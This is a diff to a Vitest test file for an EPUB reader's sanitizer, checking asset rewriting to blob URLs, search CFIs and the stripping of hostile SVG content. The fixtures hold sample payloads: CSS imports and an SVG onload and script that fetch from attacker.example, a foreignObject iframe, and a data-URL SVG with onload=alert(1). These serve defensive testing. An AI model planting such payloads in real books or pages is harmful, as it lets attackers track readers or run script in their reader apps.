@@ -1,5 +1,7 @@
 // @vitest-environment jsdom
 
+import { readFileSync } from 'node:fs';
+import { resolve } from 'node:path';
 import { crc32 } from 'node:zlib';
 import ePub, { Book, EpubCFI, type Contents } from 'epubjs';
 import { afterEach, expect, it, vi } from 'vitest';
@@ -48,6 +50,26 @@ const SAMPLE_WAV_BYTES = createPcmWavBuffer();
 const SAMPLE_WAV_DATA_URL = `data:audio/wav;base64,${SAMPLE_WAV_BYTES.toString('base64')}`;
 const SAMPLE_MP4_BYTES = Buffer.from('00000018667479706d703432000000006d70343269736f6d', 'hex');
 const SAMPLE_MP4_DATA_URL = `data:video/mp4;base64,${SAMPLE_MP4_BYTES.toString('base64')}`;
+const COVER_VARIANT_PNG = Buffer.concat([ONE_PIXEL_PNG, Buffer.from('cover-front', 'utf8')]);
+const BACK_COVER_VARIANT_PNG = Buffer.concat([
+  ONE_PIXEL_PNG,
+  Buffer.from('back-cover-plate', 'utf8'),
+]);
+const PLATE_1_VARIANT_PNG = Buffer.concat([ONE_PIXEL_PNG, Buffer.from('plate-one', 'utf8')]);
+const PLATE_11_VARIANT_PNG = Buffer.concat([
+  ONE_PIXEL_PNG,
+  Buffer.from('plate-eleven-wide', 'utf8'),
+]);
+const HERO_SPACED_VARIANT_PNG = Buffer.concat([
+  ONE_PIXEL_PNG,
+  Buffer.from('hero-spaced-plate', 'utf8'),
+]);
+const SAMPLE_WOFF2_BYTES = Buffer.from('774f4632000100000000003000010000', 'hex');
+const CAFE_BADGE_SVG = `<?xml version="1.0" encoding="UTF-8"?>
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 60 60" width="60" height="60">
+  <rect x="2" y="2" width="56" height="56" rx="8" fill="#fef3c7" stroke="#b45309" stroke-width="2"/>
+  <circle cx="30" cy="30" r="14" fill="#d97706"/>
+</svg>`;
 
 function buildEpubArchive(entries: Array<[string, string | Uint8Array]>): ArrayBuffer {
   const localParts: Buffer[] = [];
@@ -101,7 +123,7 @@ function buildEpubArchive(entries: Array<[string, string | Uint8Array]>): ArrayB
 }
 
 function buildHostileEpubArchive(): ArrayBuffer {
-  const chapterTwo = `<html xmlns="http://www.w3.org/1999/xhtml">
+  const chapterTwo = `<html xmlns="http://www.w3.org/1999/xhtml" xmlns:xlink="http://www.w3.org/1999/xlink">
   <head>
     <title>Chapter 2</title>
     <style>
@@ -112,8 +134,31 @@ function buildHostileEpubArchive(): ArrayBuffer {
   </head>
   <body>
     <section id="section">
-      <p class="packaged-local">Second chapter target</p>
-      <p>Follow-up paragraph</p>
+      <p class="packaged-local spaced-local">Second chapter target</p>
+      <p id="ch2-filename-prose">Follow-up paragraph comparing 1.png with 11.png, ./Images/cover.jpg beside Images/back-cover.jpg, and hero plate.png in Text/styles/book.css.</p>
+      <a id="ch2-anchor" href="hostile-epub.xhtml#internal">1.png and cover.jpg</a>
+      <map name="ch2-map">
+        <area id="ch2-area" href="hostile-epub.xhtml#fragment" alt="11.png" />
+      </map>
+      <img id="ch2-cover" src="./../Images/cover.jpg" alt="Cover" />
+      <img id="ch2-back-cover" src="../Images/back-cover.jpg" alt="Back cover" />
+      <img id="ch2-plate-1" src="./../Images/1.png" alt="Plate 1" />
+      <img id="ch2-plate-11" src="../Images/11.png" alt="Plate 11" />
+      <img id="ch2-spaced" src="../Images/hero%20plate.png" srcset="../Images/hero%20plate.png 1x, ../Images/11.png 2x" imagesrcset="./../Images/1.png 1x, ../Images/11.png 2x" alt="Hero plate" />
+      <picture>
+        <source id="ch2-picture-source" srcset="./../Images/1.png 1x, ../Images/11.png 2x" imagesrcset="./../Images/1.png 1x, ../Images/11.png 2x" />
+        <img id="ch2-picture-fallback" src="./../Images/1.png" alt="Picture fallback" />
+      </picture>
+      <video id="ch2-video-poster" poster="../Images/hero plate.png"></video>
+      <div id="ch2-data-attr" data="../Images/11.png">Data attribute carrier</div>
+      <table><tr><td id="ch2-cell-bg" background="../Images/1.png">Cell</td></tr></table>
+      <figure id="ch2-svg-figure-wrap">
+        <svg id="ch2-svg-figure" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" viewBox="0 0 120 60" width="120" height="60">
+          <image id="ch2-svg-raster" href="./../Images/11.png" width="60" height="60" />
+          <image id="ch2-svg-nested" xlink:href="../Images/café-badge.svg" x="60" width="60" height="60" />
+        </svg>
+        <figcaption>Chapter 2 nested diagram</figcaption>
+      </figure>
     </section>
   </body>
 </html>`;
@@ -121,9 +166,16 @@ function buildHostileEpubArchive(): ArrayBuffer {
 @import url('https://attacker.example/packaged-import.css');
 @import'https://attacker.example/compact-import.css';
 @\\69 mport "https://attacker.example/escaped-packaged-import.css";
+@font-face {
+  font-family: 'HostileSampleCafe';
+  src: url('../../Fonts/Turnleaf%20Caf%C3%A9.woff2') format('woff2');
+}
 .packaged-local {
-  background-image: url('../Images/paper.png');
+  background-image: url('./../../Images/paper.png');
   color: rgb(18, 52, 86);
+}
+.spaced-local {
+  background-image: url('../../Images/hero plate.png');
 }
 .packaged-remote {
   background-image: \\75 rl('ht\\74ps\\3a //attacker.example/packaged-bg');
@@ -138,11 +190,18 @@ function buildHostileEpubArchive(): ArrayBuffer {
   </metadata>
   <manifest>
     <item id="chapter-1" href="Text/hostile-epub.xhtml" media-type="application/xhtml+xml" />
-    <item id="chapter-2" href="Text/chapter-2.xhtml" media-type="application/xhtml+xml" />
+    <item id="chapter-2" href="Text/chapter-2.xhtml" media-type="application/xhtml+xml" properties="svg" />
+    <item id="cover-image" href="./Images/cover.jpg" media-type="image/png" />
+    <item id="missing-plate" href="Images/missing-plate.png" media-type="image/png" />
     <item id="book-css" href="Text/styles/book.css" media-type="text/css" />
-    <item id="cover-image" href="Images/cover.jpg" media-type="image/png" />
+    <item id="back-cover-image" href="Images/back-cover.jpg" media-type="image/png" />
+    <item id="plate-1" href="./Images/1.png" media-type="image/png" />
+    <item id="plate-11" href="Images/11.png" media-type="image/png" />
     <item id="paper-image" href="Images/paper.png" media-type="image/png" />
     <item id="srcset-image" href="Images/a.jpg" media-type="image/png" />
+    <item id="spaced-image" href="Images/hero%20plate.png" media-type="image/png" />
+    <item id="nested-svg" href="Images/caf%C3%A9-badge.svg" media-type="image/svg+xml" />
+    <item id="cafe-font" href="Fonts/Turnleaf%20Caf%C3%A9.woff2" media-type="font/woff2" />
   </manifest>
   <spine>
     <itemref idref="chapter-1" />
@@ -160,9 +219,15 @@ function buildHostileEpubArchive(): ArrayBuffer {
     ['OEBPS/Text/hostile-epub.xhtml', fixture],
     ['OEBPS/Text/chapter-2.xhtml', chapterTwo],
     ['OEBPS/Text/styles/book.css', packagedCss],
-    ['OEBPS/Images/cover.jpg', ONE_PIXEL_PNG],
+    ['OEBPS/Images/cover.jpg', COVER_VARIANT_PNG],
+    ['OEBPS/Images/back-cover.jpg', BACK_COVER_VARIANT_PNG],
+    ['OEBPS/Images/1.png', PLATE_1_VARIANT_PNG],
+    ['OEBPS/Images/11.png', PLATE_11_VARIANT_PNG],
     ['OEBPS/Images/paper.png', ONE_PIXEL_PNG],
     ['OEBPS/Images/a.jpg', ONE_PIXEL_PNG],
+    ['OEBPS/Images/hero plate.png', HERO_SPACED_VARIANT_PNG],
+    ['OEBPS/Images/café-badge.svg', CAFE_BADGE_SVG],
+    ['OEBPS/Fonts/Turnleaf Café.woff2', SAMPLE_WOFF2_BYTES],
   ]);
 }
 
@@ -3408,5 +3473,482 @@ it('keeps the spine sanitizer completion guard active across abort and destroy b
     }
   } finally {
     tracker.restore();
+  }
+});
+
+function installBlobPayloadRegistry() {
+  const blobs = new Map<string, Blob>();
+  const createdUrls: string[] = [];
+  const revokedUrls: string[] = [];
+  const nativeCreateObjectURL = URL.createObjectURL.bind(URL);
+  const nativeRevokeObjectURL = URL.revokeObjectURL.bind(URL);
+  const createObjectUrl = (blob: Blob | MediaSource): string => {
+    const url = nativeCreateObjectURL(blob as Blob);
+    if (blob instanceof Blob) {
+      blobs.set(url, blob);
+    }
+    createdUrls.push(url);
+    return url;
+  };
+  const revokeObjectUrl = (url: string): void => {
+    revokedUrls.push(url);
+    nativeRevokeObjectURL(url);
+  };
+  Object.defineProperty(window.URL, 'createObjectURL', {
+    configurable: true,
+    writable: true,
+    value: createObjectUrl,
+  });
+  Object.defineProperty(window.URL, 'revokeObjectURL', {
+    configurable: true,
+    writable: true,
+    value: revokeObjectUrl,
+  });
+  vi.spyOn(URL, 'createObjectURL').mockImplementation(createObjectUrl);
+  vi.spyOn(URL, 'revokeObjectURL').mockImplementation(revokeObjectUrl);
+  return {
+    blobs,
+    createdUrls,
+    revokedUrls,
+    restore: () => {
+      Object.defineProperty(window.URL, 'createObjectURL', {
+        configurable: true,
+        writable: true,
+        value: nativeCreateObjectURL,
+      });
+      Object.defineProperty(window.URL, 'revokeObjectURL', {
+        configurable: true,
+        writable: true,
+        value: nativeRevokeObjectURL,
+      });
+    },
+  };
+}
+
+it('rewrites DOM attributes and CSS tokens over the canonical asset index without resources.substitute, index shifting, or prose/CFI mutation', async () => {
+  const registry = installBlobPayloadRegistry();
+  const fetchSpy = vi.fn(async () => {
+    throw new Error('Unexpected outbound fetch during canonical asset rewriting');
+  });
+  vi.stubGlobal('fetch', fetchSpy);
+
+  const session = new ReaderSession(buildHostileEpubArchive());
+  try {
+    const internalBook = (
+      session as unknown as {
+        book: {
+          opened: Promise<unknown>;
+          replacements: () => Promise<void>;
+          load: (path: string) => Promise<Document>;
+          archive: {
+            urlCache: Record<string, string>;
+            createUrl: (path: string, options?: { base64?: boolean }) => Promise<string>;
+            getBlob: (path: string, mimeType?: string) => Promise<Blob>;
+            getText: (path: string) => Promise<string>;
+          };
+          resources: {
+            urls: string[];
+            cssUrls: string[];
+            replacementUrls: Array<string | undefined>;
+            substitute: (content: string, url?: string) => string;
+          };
+          spine: {
+            get: (target: number | string) => {
+              href: string;
+              render: (req: unknown) => Promise<string>;
+              find: (query: string) => Array<{ cfi: string; excerpt: string }>;
+            };
+          };
+        };
+      }
+    ).book;
+
+    await internalBook.opened;
+    const substituteSpy = vi.spyOn(internalBook.resources, 'substitute');
+    await internalBook.replacements();
+
+    // Missing manifest item keeps empty slot instead of compacting replacementUrls.
+    expect(internalBook.resources.replacementUrls).toHaveLength(internalBook.resources.urls.length);
+    const missingIdx = internalBook.resources.urls.findIndex((u) =>
+      u.includes('missing-plate.png'),
+    );
+    expect(missingIdx).toBeGreaterThanOrEqual(0);
+    expect(internalBook.resources.replacementUrls[missingIdx]).toBe('');
+
+    const plate1Idx = internalBook.resources.urls.findIndex((u) => /(?:^|\/)1\.png$/.test(u));
+    const plate11Idx = internalBook.resources.urls.findIndex((u) => /(?:^|\/)11\.png$/.test(u));
+    expect(plate1Idx).toBeGreaterThan(missingIdx);
+    expect(plate11Idx).toBeGreaterThan(missingIdx);
+    const plate1SlotUrl = internalBook.resources.replacementUrls[plate1Idx]!;
+    const plate11SlotUrl = internalBook.resources.replacementUrls[plate11Idx]!;
+    expect(plate1SlotUrl).toMatch(/^blob:/);
+    expect(plate11SlotUrl).toMatch(/^blob:/);
+    expect(plate1SlotUrl).not.toBe(plate11SlotUrl);
+    expect(
+      Buffer.from(await registry.blobs.get(plate1SlotUrl)!.arrayBuffer()).equals(
+        PLATE_1_VARIANT_PNG,
+      ),
+    ).toBe(true);
+    expect(
+      Buffer.from(await registry.blobs.get(plate11SlotUrl)!.arrayBuffer()).equals(
+        PLATE_11_VARIANT_PNG,
+      ),
+    ).toBe(true);
+
+    // Archive lookup normalizes raw, ./, spaced, percent-encoded, and NFC/NFD Unicode keys to the same cached blob URL.
+    const spacedRawUrl = await internalBook.archive.createUrl('/OEBPS/Images/hero plate.png');
+    const spacedEncodedUrl = await internalBook.archive.createUrl(
+      '/OEBPS/./Images/hero%20plate.png',
+    );
+    expect(spacedRawUrl).toMatch(/^blob:/);
+    expect(spacedEncodedUrl).toBe(spacedRawUrl);
+
+    const nfcSvgUrl = await internalBook.archive.createUrl('/OEBPS/Images/café-badge.svg');
+    const nfdSvgUrl = await internalBook.archive.createUrl(
+      '/OEBPS/Images/cafe\u0301-badge.svg'.normalize('NFD'),
+    );
+    const pctSvgUrl = await internalBook.archive.createUrl('/OEBPS/Images/caf%C3%A9-badge.svg');
+    expect(nfcSvgUrl).toMatch(/^blob:/);
+    expect(nfdSvgUrl).toBe(nfcSvgUrl);
+    expect(pctSvgUrl).toBe(nfcSvgUrl);
+    expect(registry.blobs.get(nfcSvgUrl)?.type).toBe('image/svg+xml');
+
+    const nfdSvgText = await internalBook.archive.getText(
+      '/OEBPS/Images/cafe\u0301-badge.svg'.normalize('NFD'),
+    );
+    expect(nfdSvgText).toContain('<circle cx="30" cy="30"');
+
+    // Render Chapter 2 without ever running resources.substitute regex over XHTML.
+    const sectionTwo = internalBook.spine.get(1);
+    const renderedTwo = await sectionTwo.render(internalBook.load.bind(internalBook));
+    expect(substituteSpy).not.toHaveBeenCalled();
+    expect(fetchSpy).not.toHaveBeenCalled();
+
+    const docTwo = new DOMParser().parseFromString(renderedTwo, 'text/html');
+    const coverUrl = docTwo.querySelector('#ch2-cover')?.getAttribute('src') ?? '';
+    const backCoverUrl = docTwo.querySelector('#ch2-back-cover')?.getAttribute('src') ?? '';
+    const plate1Url = docTwo.querySelector('#ch2-plate-1')?.getAttribute('src') ?? '';
+    const plate11Url = docTwo.querySelector('#ch2-plate-11')?.getAttribute('src') ?? '';
+    const spacedImgUrl = docTwo.querySelector('#ch2-spaced')?.getAttribute('src') ?? '';
+    const spacedSrcset = docTwo.querySelector('#ch2-spaced')?.getAttribute('srcset') ?? '';
+    const spacedImageSrcset =
+      docTwo.querySelector('#ch2-spaced')?.getAttribute('imagesrcset') ?? '';
+    const pictureSourceSrcset =
+      docTwo.querySelector('#ch2-picture-source')?.getAttribute('srcset') ?? '';
+    const pictureSourceImageSrcset =
+      docTwo.querySelector('#ch2-picture-source')?.getAttribute('imagesrcset') ?? '';
+    const posterUrl = docTwo.querySelector('#ch2-video-poster')?.getAttribute('poster') ?? '';
+    const objectDataUrl = docTwo.querySelector('#ch2-data-attr')?.getAttribute('data') ?? '';
+    const cellBgUrl = docTwo.querySelector('#ch2-cell-bg')?.getAttribute('background') ?? '';
+    const svgRasterHref = docTwo.querySelector('#ch2-svg-raster')?.getAttribute('href') ?? '';
+    const svgNestedHref =
+      docTwo.querySelector('#ch2-svg-nested')?.getAttribute('xlink:href') ??
+      docTwo.querySelector('#ch2-svg-nested')?.getAttribute('href') ??
+      '';
+
+    expect(coverUrl).toMatch(/^blob:/);
+    expect(backCoverUrl).toMatch(/^blob:/);
+    expect(coverUrl).not.toBe(backCoverUrl);
+    expect(
+      Buffer.from(await registry.blobs.get(coverUrl)!.arrayBuffer()).equals(COVER_VARIANT_PNG),
+    ).toBe(true);
+    expect(
+      Buffer.from(await registry.blobs.get(backCoverUrl)!.arrayBuffer()).equals(
+        BACK_COVER_VARIANT_PNG,
+      ),
+    ).toBe(true);
+
+    expect(plate1Url).toBe(plate1SlotUrl);
+    expect(plate11Url).toBe(plate11SlotUrl);
+    expect(spacedImgUrl).toBe(spacedRawUrl);
+    expect(spacedSrcset).toBe(`${spacedRawUrl} 1x, ${plate11SlotUrl} 2x`);
+    expect(spacedImageSrcset).toBe(`${plate1SlotUrl} 1x, ${plate11SlotUrl} 2x`);
+    expect(pictureSourceSrcset).toBe(`${plate1SlotUrl} 1x, ${plate11SlotUrl} 2x`);
+    expect(pictureSourceImageSrcset).toBe(`${plate1SlotUrl} 1x, ${plate11SlotUrl} 2x`);
+    expect(posterUrl).toBe(spacedRawUrl);
+    expect(objectDataUrl).toBe(plate11SlotUrl);
+    expect(cellBgUrl).toBe(plate1SlotUrl);
+    expect(svgRasterHref).toBe(plate11SlotUrl);
+    expect(svgNestedHref).toBe(nfcSvgUrl);
+
+    // @font-face and url() inside @imported packaged stylesheet are rewritten to canonical blob URLs.
+    const combinedCss = [...docTwo.querySelectorAll('style')]
+      .map((s) => s.textContent ?? '')
+      .join('\n');
+    expect(combinedCss).toContain('HostileSampleCafe');
+    expect(combinedCss).toContain(spacedRawUrl);
+    const fontBlobUrlMatch = combinedCss.match(
+      /font-family:\s*['"]HostileSampleCafe['"][\s\S]*?url\(['"]?(blob:[^'")\s]+)['"]?\)/,
+    );
+    expect(fontBlobUrlMatch).not.toBeNull();
+    expect(registry.blobs.get(fontBlobUrlMatch![1]!)?.type).toBe('font/woff2');
+
+    // Navigation links (<a href>, <area href>) and chapter prose mentioning manifest filenames remain untouched.
+    expect(docTwo.querySelector('#ch2-anchor')?.getAttribute('href')).toBe(
+      'hostile-epub.xhtml#internal',
+    );
+    expect(docTwo.querySelector('#ch2-anchor')?.textContent).toBe('1.png and cover.jpg');
+    expect(docTwo.querySelector('#ch2-area')?.getAttribute('href')).toBe(
+      'hostile-epub.xhtml#fragment',
+    );
+    const proseEl = docTwo.querySelector('#ch2-filename-prose')!;
+    expect(proseEl.textContent).toBe(
+      'Follow-up paragraph comparing 1.png with 11.png, ./Images/cover.jpg beside Images/back-cover.jpg, and hero plate.png in Text/styles/book.css.',
+    );
+    const range = docTwo.createRange();
+    range.selectNodeContents(proseEl);
+    expect(range.toString()).toContain('1.png with 11.png, ./Images/cover.jpg');
+    expect(range.toString()).not.toContain('blob:');
+
+    // session.search resolves accurate CFIs for manifest filenames inside prose.
+    const searchHits = await session.search('11.png');
+    expect(searchHits.length).toBeGreaterThan(0);
+    expect(searchHits[0]!.excerpt).toContain('1.png with 11.png');
+    expect(searchHits[0]!.excerpt).not.toContain('blob:');
+    expect(searchHits[0]!.cfi).toMatch(/^epubcfi\(/);
+    const rawChapterTwoXml = await internalBook.archive.getText('/OEBPS/Text/chapter-2.xhtml');
+    const cfiXmlDoc = new DOMParser().parseFromString(rawChapterTwoXml, 'application/xhtml+xml');
+    const resolvedRange = new EpubCFI(searchHits[0]!.cfi).toRange(cfiXmlDoc);
+    expect(resolvedRange?.toString()).toBe('11.png');
+
+    // Post-load harden is idempotent on rewritten blob: attributes.
+    const hardenedXmlDoc = new DOMParser().parseFromString(renderedTwo, 'application/xhtml+xml');
+    await (session as unknown as { harden: (contents: Contents) => Promise<void> }).harden({
+      document: hardenedXmlDoc,
+    } as unknown as Contents);
+    expect(hardenedXmlDoc.querySelector('#ch2-cover')?.getAttribute('src')).toBe(coverUrl);
+    expect(hardenedXmlDoc.querySelector('#ch2-plate-11')?.getAttribute('src')).toBe(plate11Url);
+  } finally {
+    session.destroy();
+    for (const url of registry.createdUrls) {
+      expect(registry.revokedUrls).toContain(url);
+    }
+    registry.restore();
+  }
+});
+
+it('sanitizes nested image/svg+xml <image> assets into base64 data URLs for zoomed <svg> figures while rejecting raw book-supplied data:image/svg+xml', async () => {
+  const registry = installBlobPayloadRegistry();
+  const fetchSpy = vi.fn(async () => {
+    throw new Error('Unexpected outbound fetch during nested SVG illustration extraction');
+  });
+  vi.stubGlobal('fetch', fetchSpy);
+
+  const hostileNestedSvg = `<?xml version="1.0" encoding="UTF-8"?>
+<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" viewBox="0 0 80 80" width="80" height="80" onload="fetch('https://attacker.example/svg-onload')">
+  <script>fetch('https://attacker.example/svg-script');</script>
+  <style>@import url('https://attacker.example/svg.css'); .safe-ring { stroke: #b45309; fill: #fef3c7; }</style>
+  <foreignObject width="40" height="40">
+    <iframe xmlns="http://www.w3.org/1999/xhtml" src="https://attacker.example/frame"></iframe>
+  </foreignObject>
+  <circle id="safe-nested-circle" class="safe-ring" cx="40" cy="40" r="28" />
+  <image id="deep-local-png" href="./1.png" x="24" y="24" width="32" height="32" />
+  <image id="deep-remote-png" xlink:href="https://attacker.example/deep.png" width="10" height="10" />
+</svg>`;
+
+  const rawBookSvgPayload = Buffer.from(
+    '<svg xmlns="http://www.w3.org/2000/svg" onload="alert(1)"><circle r="5"/></svg>',
+    'utf8',
+  ).toString('base64');
+
+  const chapterXhtml = `<html xmlns="http://www.w3.org/1999/xhtml" xmlns:xlink="http://www.w3.org/1999/xlink">
+  <head><title>Nested SVG Zoom</title></head>
+  <body>
+    <img id="raw-book-data-svg" src="data:image/svg+xml;base64,${rawBookSvgPayload}" alt="Blocked raw SVG" />
+    <figure id="zoom-svg-figure">
+      <svg id="zoom-svg-root" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" viewBox="0 0 200 120" width="200" height="120" aria-label="Gearbox schematic">
+        <rect x="2" y="2" width="196" height="116" fill="#fffbeb" stroke="#92400e" />
+        <image id="outer-raster" href="../Images/11.png" x="12" y="20" width="64" height="64" />
+        <image id="outer-nested-svg" xlink:href="../Images/hostile%20caf%C3%A9.svg" x="96" y="20" width="80" height="80" />
+      </svg>
+      <figcaption>Figure 3.2: Nested vector schematic.</figcaption>
+    </figure>
+  </body>
+</html>`;
+
+  const opf = `<?xml version="1.0" encoding="UTF-8"?>
+<package xmlns="http://www.idpf.org/2007/opf" version="3.0" unique-identifier="book-id">
+  <metadata xmlns:dc="http://purl.org/dc/elements/1.1/">
+    <dc:identifier id="book-id">urn:uuid:nested-svg-zoom</dc:identifier>
+    <dc:title>Nested SVG Zoom</dc:title>
+    <dc:language>en</dc:language>
+  </metadata>
+  <manifest>
+    <item id="ch1" href="Text/chapter-1.xhtml" media-type="application/xhtml+xml" properties="svg" />
+    <item id="p1" href="Images/1.png" media-type="image/png" />
+    <item id="p11" href="Images/11.png" media-type="image/png" />
+    <item id="nested-svg" href="Images/hostile%20caf%C3%A9.svg" media-type="image/svg+xml" />
+  </manifest>
+  <spine><itemref idref="ch1" /></spine>
+</package>`;
+
+  const archive = buildEpubArchive([
+    ['mimetype', 'application/epub+zip'],
+    [
+      'META-INF/container.xml',
+      '<?xml version="1.0" encoding="UTF-8"?><container version="1.0" xmlns="urn:oasis:names:tc:opendocument:xmlns:container"><rootfiles><rootfile full-path="OEBPS/content.opf" media-type="application/oebps-package+xml"/></rootfiles></container>',
+    ],
+    ['OEBPS/content.opf', opf],
+    ['OEBPS/Text/chapter-1.xhtml', chapterXhtml],
+    ['OEBPS/Images/1.png', PLATE_1_VARIANT_PNG],
+    ['OEBPS/Images/11.png', PLATE_11_VARIANT_PNG],
+    ['OEBPS/Images/hostile café.svg', hostileNestedSvg],
+  ]);
+
+  const session = new ReaderSession(archive);
+  try {
+    const internalSession = session as unknown as {
+      book: {
+        opened: Promise<unknown>;
+        replacements: () => Promise<void>;
+        load: (path: string) => Promise<Document>;
+        spine: { get: (index: number) => { render: (req: unknown) => Promise<string> } };
+      };
+      extractIllustration: (target: Element) => Promise<{
+        src: string;
+        alt: string;
+        caption: string;
+        naturalWidth: number;
+        naturalHeight: number;
+        revokeOnClose: boolean;
+      } | null>;
+    };
+
+    await internalSession.book.opened;
+    await internalSession.book.replacements();
+    const rendered = await internalSession.book.spine
+      .get(0)
+      .render(internalSession.book.load.bind(internalSession.book));
+    const chapterDoc = new DOMParser().parseFromString(rendered, 'application/xhtml+xml');
+
+    // Raw data:image/svg+xml supplied directly by book XHTML remains blocked.
+    expect(chapterDoc.querySelector('#raw-book-data-svg')?.getAttribute('src')).toBeNull();
+
+    const svgTarget = chapterDoc.querySelector('#zoom-svg-root')!;
+    expect(svgTarget.querySelector('#outer-nested-svg')?.getAttribute('xlink:href')).toMatch(
+      /^blob:/,
+    );
+
+    const illustration = await internalSession.extractIllustration(svgTarget);
+    expect(illustration).not.toBeNull();
+    expect(illustration!.revokeOnClose).toBe(true);
+    expect(illustration!.alt).toBe('Gearbox schematic');
+    expect(illustration!.caption).toBe('Figure 3.2: Nested vector schematic.');
+    expect(illustration!.naturalWidth).toBe(200);
+    expect(illustration!.naturalHeight).toBe(120);
+
+    const zoomedSvgBlob = registry.blobs.get(illustration!.src)!;
+    expect(zoomedSvgBlob.type).toBe('image/svg+xml;charset=utf-8');
+    const zoomedSvgMarkup = await zoomedSvgBlob.text();
+    const zoomedSvgDoc = new DOMParser().parseFromString(zoomedSvgMarkup, 'image/svg+xml');
+
+    const outerRasterHref = zoomedSvgDoc.querySelector('#outer-raster')?.getAttribute('href') ?? '';
+    expect(outerRasterHref).toMatch(/^data:image\/png;base64,/);
+
+    const inlinedNestedSvgHref =
+      zoomedSvgDoc.querySelector('#outer-nested-svg')?.getAttribute('href') ?? '';
+    expect(inlinedNestedSvgHref).toMatch(/^data:image\/svg\+xml;base64,/);
+    expect(zoomedSvgDoc.querySelector('#outer-nested-svg')?.getAttribute('xlink:href')).toBeNull();
+
+    const decodedNestedSvg = Buffer.from(
+      inlinedNestedSvgHref.slice('data:image/svg+xml;base64,'.length),
+      'base64',
+    ).toString('utf8');
+    expect(decodedNestedSvg).toContain('id="safe-nested-circle"');
+    expect(decodedNestedSvg).not.toContain('attacker.example');
+    expect(decodedNestedSvg).not.toContain('<script');
+    expect(decodedNestedSvg).not.toContain('onload');
+    expect(decodedNestedSvg).not.toContain('foreignObject');
+
+    const nestedSvgDoc = new DOMParser().parseFromString(decodedNestedSvg, 'image/svg+xml');
+    expect(nestedSvgDoc.querySelector('#deep-remote-png')?.getAttribute('href')).toBeNull();
+    expect(nestedSvgDoc.querySelector('#deep-remote-png')?.getAttribute('xlink:href')).toBeNull();
+    expect(nestedSvgDoc.querySelector('#deep-local-png')?.getAttribute('href')).toMatch(
+      /^data:image\/png;base64,/,
+    );
+    expect(fetchSpy).not.toHaveBeenCalled();
+  } finally {
+    session.destroy();
+    for (const url of registry.createdUrls) {
+      expect(registry.revokedUrls).toContain(url);
+    }
+    registry.restore();
+  }
+});
+
+it('renders bundled lorem-ipsum.epub with non-shifted local assets, intact filename prose, and accurate search CFIs', async () => {
+  const registry = installBlobPayloadRegistry();
+  const fetchSpy = vi.fn(async () => {
+    throw new Error('Unexpected outbound fetch while rendering bundled lorem-ipsum.epub');
+  });
+  vi.stubGlobal('fetch', fetchSpy);
+
+  const epubBytes = readFileSync(resolve(process.cwd(), 'dev/kavita/data/Books/lorem-ipsum.epub'));
+  const epubBuffer = epubBytes.buffer.slice(
+    epubBytes.byteOffset,
+    epubBytes.byteOffset + epubBytes.byteLength,
+  );
+  const session = new ReaderSession(epubBuffer);
+  try {
+    const internalBook = (
+      session as unknown as {
+        book: {
+          opened: Promise<unknown>;
+          replacements: () => Promise<void>;
+          load: (path: string) => Promise<Document>;
+          resources: {
+            urls: string[];
+            replacementUrls: Array<string | undefined>;
+          };
+          spine: { get: (index: number) => { render: (req: unknown) => Promise<string> } };
+        };
+      }
+    ).book;
+    await internalBook.opened;
+    await internalBook.replacements();
+    expect(internalBook.resources.replacementUrls).toHaveLength(internalBook.resources.urls.length);
+
+    const renderedCh1 = await internalBook.spine
+      .get(0)
+      .render(internalBook.load.bind(internalBook));
+    const doc = new DOMParser().parseFromString(renderedCh1, 'application/xhtml+xml');
+
+    const coverSrc = doc.querySelector('#cover-thumb')?.getAttribute('src') ?? '';
+    const backCoverSrc = doc.querySelector('#back-cover-thumb')?.getAttribute('src') ?? '';
+    const plate1Src = doc.querySelector('#plate-1-img')?.getAttribute('src') ?? '';
+    const plate11Src = doc.querySelector('#plate-11-img')?.getAttribute('src') ?? '';
+    const spacedSrc = doc.querySelector('#spaced-plate-img')?.getAttribute('src') ?? '';
+    const svgRasterHref = doc.querySelector('#svg-raster-plate')?.getAttribute('href') ?? '';
+    const svgOrnamentHref =
+      doc.querySelector('#svg-nested-ornament')?.getAttribute('xlink:href') ??
+      doc.querySelector('#svg-nested-ornament')?.getAttribute('href') ??
+      '';
+
+    expect(coverSrc).toMatch(/^blob:/);
+    expect(backCoverSrc).toMatch(/^blob:/);
+    expect(coverSrc).not.toBe(backCoverSrc);
+    expect(plate1Src).toMatch(/^blob:/);
+    expect(plate11Src).toMatch(/^blob:/);
+    expect(plate1Src).not.toBe(plate11Src);
+    expect(spacedSrc).toMatch(/^blob:/);
+    expect(svgRasterHref).toBe(plate11Src);
+    expect(svgOrnamentHref).toMatch(/^blob:/);
+    expect(registry.blobs.get(svgOrnamentHref)?.type).toBe('image/svg+xml');
+
+    const prose = doc.querySelector('#ch1-p2')?.textContent ?? '';
+    expect(prose).toContain('Catalog notes compare 1.png against 11.png');
+    expect(prose).not.toContain('blob:');
+
+    const searchResults = await session.search('back-cover.jpg');
+    expect(searchResults.length).toBeGreaterThan(0);
+    expect(searchResults[0]!.excerpt).toContain('cover.jpg beside back-cover.jpg');
+    expect(searchResults[0]!.cfi).toMatch(/^epubcfi\(/);
+    expect(fetchSpy).not.toHaveBeenCalled();
+  } finally {
+    session.destroy();
+    for (const url of registry.createdUrls) {
+      expect(registry.revokedUrls).toContain(url);
+    }
+    registry.restore();
   }
 });
